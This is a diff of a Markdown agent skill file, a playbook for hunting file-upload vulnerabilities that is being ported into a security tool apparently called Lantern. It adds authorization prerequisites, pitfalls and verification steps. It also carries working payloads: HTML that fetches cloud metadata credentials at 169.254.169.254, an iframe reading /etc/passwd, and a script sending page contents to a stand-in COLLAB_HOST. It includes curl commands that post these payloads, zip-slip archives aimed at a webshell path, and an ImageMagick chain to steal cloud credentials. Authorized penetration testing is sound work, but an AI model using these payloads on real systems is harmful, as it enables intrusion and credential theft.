@@ -1,11 +1,68 @@
 ---
 name: hunt-file-upload
-description: "Hunt file upload bugs — RCE via webshell, XSS via SVG/HTML, SSRF via XXE in DOCX, path traversal via filename. Bypass tables (10 techniques): double extension (shell.php.jpg if server checks last ext only), magic bytes spoofing (PNG header on PHP), null byte (shell.php\0.jpg), case (PHP, .Php, .pHP), .htaccess upload to enable execution, SVG with <script>, HTML/SVG XSS, DOCX with embedded XXE, ZIP slip (../../../etc/passwd in archive), polyglot files. Detection: any /upload, /avatar, /profile-picture, /attachment, /import endpoint. Test: upload PHP/JSP/ASPX shells, request via direct URL, check response. Validate: actual code execution (whoami output) for RCE; reflected XSS in profile-photo URL. Use when testing file upload features, avatar/attachment endpoints, import/export functions, XML/DOCX/ZIP processors. Real paid examples."
-sources: hackerone_public, cve_database, owasp, public_research
-report_count: 5
+description: "Hunt file-upload flaws: webshells, polyglots, SVG/HTML XSS, XXE, and path traversal."
+version: 1.1.0
+license: MIT
+platforms: [linux]
+metadata:
+  tags: [file-upload, hunt, redteam]
+  category: redteam
 ---
 
-## 9. FILE UPLOAD
+## Lantern Tool Mapping
+
+This playbook is ported from `uphiago/recon-skills` (MIT) and adapted for
+Lantern. Use Lantern's native tools where they cover the step: `http_probe`,
+`dns_lookup`, `subdomain_enum`, `port_scan`, `tls_inspect`, `dir_bruteforce`,
+`waf_fingerprint`, `api_schema_scan`, `graphql_introspect`, `secret_scan`, and
+`code_run` (offline sandbox). External tools named below are optional; use them
+only when installed and allowlisted. Every request is checked by Lantern's scope
+and offensive-testing gates; this prose does not grant authorization.
+
+## When to Use
+
+- Testing file upload features, avatar/attachment endpoints, import/export functions, XML/DOCX/ZIP processors.
+
+## Prerequisites
+
+- Explicit authorization, target boundaries, and rate limits for the target.
+- Tooling: `curl`, `python3`.
+- A writable evidence directory: `export OUTPUT_DIR="${OUTPUT_DIR:-./output}" && mkdir -p "$OUTPUT_DIR"`.
+- For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.
+
+## How to Run
+
+```bash
+# Set once per engagement; every step below uses these.
+TARGET="example.com"   # or the engagement target
+export OUTPUT_DIR="${OUTPUT_DIR:-./output}"
+
+# Target: invoice generators, report exporters, screenshot services
+# Inject HTML that causes headless Chrome to fetch internal resources
+
+# SSRF via CSS import
+PAYLOAD='<html><head><style>@import url("http://169.254.169.254/latest/meta-data/");</style></head><body>test</body></html>'
+
+# SSRF via HTML iframe
+PAYLOAD='<html><body><iframe src="http://169.254.169.254/latest/meta-data/iam/security-credentials/" width="1000" height="1000"></iframe></body></html>'
+
+# Local file read
+PAYLOAD='<html><body><iframe src="file:///etc/passwd" width="1000" height="1000"></iframe></body></html>'
+
+# JavaScript execution (if sandbox not enforced)
+export PAYLOAD='<html><body><script>fetch("http://COLLAB_HOST/chrome-rce?d="+encodeURIComponent(document.documentElement.innerHTML))</script></body></html>'
+
+# Test: submit HTML to any /generate-pdf, /export, /screenshot, /report endpoint
+curl --max-time 30 --connect-timeout 10 -s -X POST "https://$TARGET/api/generate-pdf" \
+  -H "Content-Type: application/json" \
+  -d "$(python3 -c 'import json,os; print(json.dumps({"html": os.environ["PAYLOAD"]}))')"
+```
+
+## Procedure
+
+The phases below are the procedure. Keep each probe bounded (`--max-time`), record evidence beneath `OUTPUT_DIR`, and stop at the stop-conditions listed in Pitfalls.
+
+## Content-Type & Extension Bypass
 
 ### Content-Type Bypass
 ```
@@ -114,14 +171,12 @@ PAYLOAD='<html><body><iframe src="http://169.254.169.254/latest/meta-data/iam/se
 PAYLOAD='<html><body><iframe src="file:///etc/passwd" width="1000" height="1000"></iframe></body></html>'
 
 # JavaScript execution (if sandbox not enforced)
-PAYLOAD='<html><body><script>
-fetch("http://COLLAB_HOST/chrome-rce?d=" + encodeURIComponent(document.documentElement.innerHTML));
-</script></body></html>'
+export PAYLOAD='<html><body><script>fetch("http://COLLAB_HOST/chrome-rce?d="+encodeURIComponent(document.documentElement.innerHTML))</script></body></html>'
 
 # Test: submit HTML to any /generate-pdf, /export, /screenshot, /report endpoint
-curl -s -X POST "https://$TARGET/api/generate-pdf" \
+curl --max-time 30 --connect-timeout 10 -s -X POST "https://$TARGET/api/generate-pdf" \
   -H "Content-Type: application/json" \
-  -d "{\"html\": \"$PAYLOAD\"}"
+  -d "$(python3 -c 'import json,os; print(json.dumps({"html": os.environ["PAYLOAD"]}))')"
 ```
 
 ---
@@ -142,9 +197,26 @@ zip -ry /tmp/symlink.zip /tmp/sym_attack/
 tar --create --file=/tmp/symlink.tar --dereference /tmp/sym_attack/
 
 # Test: upload to any /import, /extract, /unzip endpoint
-curl -s -X POST "https://$TARGET/api/import" \
+curl --max-time 30 --connect-timeout 10 -s -X POST "https://$TARGET/api/import" \
   -F "file=@/tmp/zipslip.zip"
 ```
+
+---
+
+## Pitfalls
+- **Upload without execution** — uploading a `.php` file to a directory that serves it as text/plain is not RCE. Need code execution, not just file storage.
+- **SVG XSS without same-origin rendering** — SVG uploaded to a different origin may not execute scripts due to CSP or same-origin policy. Test in the actual rendering context.
+- **Extension blacklist bypass without server-side validation** — bypassing client-side extension check proves nothing. Always test server-side acceptance.
+- **Content-Type spoofing** — changing Content-Type header doesn't change how the server processes the file. Need to confirm server-side MIME confusion.
+- **Path traversal in filename** — `../../../etc/passwd` in filename is path traversal, not upload exploit. Distinguish the two.
+
+---
+
+## Verification
+
+- Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.
+- Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.
+- Requests, responses, UTC timestamps, and tool versions are recorded beneath `${OUTPUT_DIR:-./output}` so a reviewer can reproduce the claim.
 
 ---
 
@@ -156,3 +228,9 @@ curl -s -X POST "https://$TARGET/api/import" \
 - **`hunt-ssrf`** — Image-processing libraries (ImageMagick, ffmpeg) fetch remote URLs from inside the uploaded file. Chain primitive: upload an SVG/MVG with `<image xlink:href="http://169.254.169.254/latest/meta-data/iam/security-credentials/">` or ffmpeg `concat:http://internal/...` → SSRF to AWS IMDS → cloud creds; the ImageTragick CVE-2016-3714 family is still alive on legacy farms.
 - **`security-arsenal`** — Reach for the file-upload bypass tree: 10-row extension/MIME/magic-byte bypass table (double-ext, null-byte, case variants, `.phtml`/`.phar`/`.php5`/`.pht`, `.htaccess` upload to re-enable handlers, `web.config` upload on IIS), SVG/MVG/SVGZ payloads, DOCX-XXE templates, ZIP-slip path traversal in archives, polyglot generators.
 - **`triage-validation`** — Apply the Reproducibility Gate. A file successfully uploaded but never served, never executed, never parsed by anything is not a finding — it's a write-only blob. Critical RCE requires the actual `whoami` round-trip from the uploaded shell; stored XSS requires the popup firing in a victim browser, not just the file existing on disk.
+
+### Phase X — Processing Race & CDN Cache Poisoning
+
+Processing race: upload benign file → processor validates OK → attacker overwrites with malicious file before serving.
+CDN cache poisoning via upload headers: force `Cache-Control: public, max-age=31536000` + `Content-Type: text/html` on an uploaded image.
+Zip Slip: create archive with `../../../var/www/html/shell.php` path traversal entry.
